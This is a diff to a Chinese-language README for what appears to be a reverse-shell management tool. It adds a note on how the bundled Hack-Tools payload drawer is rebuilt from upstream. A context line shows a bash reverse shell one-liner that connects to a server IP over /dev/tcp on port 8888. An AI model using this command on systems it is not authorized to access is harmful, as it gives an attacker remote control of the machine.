@@ -287,6 +287,8 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 左侧边缘常驻一个抽屉，内置 [Hack-Tools](https://github.com/LasCC/Hack-Tools)（由 `hktdist` 打包，挂在 `/hktdist/`），方便在会话里随手抄 payload 与一行命令。
 
+`web/hktdist` 不是手工抄来的静态副本，而是上游项目的 webpack 编译产物，由 `scripts/hktdist.sh` 重新生成（解析版本 → 下 `codeload` tarball → `npm install --legacy-peer-deps` 并钉住 React/TypeScript 版本 → `npm run build` → 复制 `dist/`），上游 tag、commit、构建时间写进 `web/hktdist/.hktdist.json`。`./up.sh` 每次 `docker build` 前都会先跑一遍，Dockerfile 里也有独立的 Node 构建阶段，发布工作流会在编译二进制前按上游最新 release 重建 —— 发出去的版本不会带旧副本。
+
 - 点左侧 `🛠` 标签（触屏也可从屏幕左边缘右滑）展开，`✕` 或 `Esc` 收起，再点一次标签切换。
 - iframe 懒加载：第一次展开前不请求任何资源；展开/收起状态记在 `localStorage`。
 - 需要更大空间时点 `↗` 在新标签页打开。
